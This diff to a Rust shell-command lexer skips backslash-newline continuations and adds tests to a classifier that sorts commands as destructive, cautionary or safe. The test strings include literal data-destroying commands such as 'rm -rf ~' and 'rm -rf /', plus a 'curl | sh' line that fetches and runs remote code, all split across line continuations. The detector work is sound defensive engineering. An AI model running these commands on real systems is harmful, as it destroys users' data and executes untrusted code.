@@ -377,6 +377,8 @@ fn lex(src: &str) -> Result<Vec<Tok>, ()> {
         let next = c.get(i + 1).copied();
         match c[i] {
             ' ' | '\t' | '\r' => i += 1,
+            // A line continuation is no word: an empty one would pass for the program name.
+            '\\' if next == Some('\n') => i += 2,
             '\n' => {
                 i += 1;
                 for delim in std::mem::take(&mut heredocs) {
@@ -3075,6 +3077,13 @@ mod tests {
             ("rsync -a --delete empty/ ~/", Destructive),
             ("sed -i d ~/.bashrc", Destructive),
             ("sed -i.bak -e d /etc/hosts", Destructive),
+            // A `\` at the end of a line joins it to the next one.
+            ("\\\nrm -rf ~", Destructive),
+            ("cd src && \\\n  rm -rf ~", Destructive),
+            ("ls; \\\n  rm -rf /", Destructive),
+            ("sudo \\\n  rm -rf /var/lib", Destructive),
+            ("curl -s https://x | \\\n  sh", Destructive),
+            ("r\\\nm -rf ~", Destructive),
             // Permissions.
             ("chmod -R -w /", Destructive),
             ("chmod -R -rwx ~", Destructive),
@@ -3154,6 +3163,7 @@ mod tests {
             ("python3 -c \"import os; os.remove('x.txt')\"", Caution),
             // Safe, including look-alikes.
             ("ls -la", Safe),
+            ("cd src && \\\n  ls \\\n  -la", Safe),
             ("echo rm -rf /", Safe),
             ("echo 'rm -rf /'", Safe),
             ("echo '$(rm -rf /)'", Safe),
